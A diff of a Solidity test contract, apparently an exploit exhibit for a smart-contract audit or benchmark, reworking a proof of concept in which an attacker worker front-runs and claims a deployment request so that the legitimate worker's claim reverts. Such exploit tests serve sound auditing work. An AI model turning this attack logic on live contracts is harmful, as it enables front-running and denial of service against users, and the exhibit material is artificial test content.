@@ -4,45 +4,52 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L10_r1 is ExhibitHarness {
-    address private constant USER = address(0x1234);
-    address private constant ATTACKER = address(0xA77AC);
-    address private constant LEGIT_WORKER = address(0xB0B);
+    address constant LEGIT = address(0xB0B);
+    address constant ATTACKER = address(0xBAD);
+    string constant PROPOSAL = "proposal";
+    string constant URL = "https://example.com";
 
-    function _setup() private returns (bytes32 projectA, bytes32 projectB, bytes32 reqA) {
-        projectA = keccak256("projectA");
-        projectB = keccak256("projectB");
-
-        vm.prank(USER);
-        reqA = blueprint.createProjectIDAndDeploymentRequest(projectA, "proposalA", "serverA");
-
-        vm.prank(USER);
-        blueprint.createProjectIDAndDeploymentRequest(projectB, "proposalB", "serverB");
-
-        vm.prank(LEGIT_WORKER);
+    function _register(address w) private {
+        vm.prank(w);
         blueprint.setWorkerPublicKey(hex"1234");
+    }
+
+    function _createReq(bytes32 pid) private returns (bytes32 req) {
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, PROPOSAL, URL);
+    }
+
+    function _claimProbe(string memory label, address who, bytes32 pid, bytes32 req)
+        private
+        returns (bool)
+    {
+        vm.prank(who);
+        return _probe(
+            label,
+            address(blueprint),
+            abi.encodeCall(blueprint.submitDeploymentRequest, (pid, req))
+        );
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
 
-        (bytes32 projectA, bytes32 projectB, bytes32 reqA) = _setup();
+        _register(LEGIT);
+        _register(ATTACKER);
 
-        assertEq(blueprint.getWorkerPublicKey(ATTACKER).length, 0, "attacker is registered");
+        bytes32 pidA = bytes32(uint256(0xA1));
+        bytes32 reqA = _createReq(pidA);
+        bool okBefore = _claimProbe("legitWorkerClaim", LEGIT, pidA, reqA);
+        assertTrue(okBefore, "legit claim before failed");
 
-        bytes memory data = abi.encodeWithSignature(
-            "submitDeploymentRequest(bytes32,bytes32)", projectB, reqA
-        );
+        bytes32 pidB = bytes32(uint256(0xB2));
+        bytes32 reqB = _createReq(pidB);
 
         vm.prank(ATTACKER);
-        bool ok = _bypass("mismatchedProjectRequestClaim", address(blueprint), data);
-        assertTrue(ok, "mismatched project/request claim did not succeed");
+        bool attacked = blueprint.submitDeploymentRequest(pidB, reqB);
+        assertTrue(attacked, "attacker claim failed");
 
-        (, address assignedWorker) = blueprint.requestDeploymentStatus(reqA);
-        assertTrue(assignedWorker != address(0), "no worker assigned");
-        assertTrue(assignedWorker != LEGIT_WORKER, "legit worker assigned");
-
-        vm.prank(LEGIT_WORKER);
-        vm.expectRevert();
-        blueprint.submitDeploymentRequest(projectA, reqA);
+        bool okAfter = _claimProbe("legitWorkerClaim", LEGIT, pidB, reqB);
+        assertFalse(okAfter, "legit claim after should revert");
     }
 }
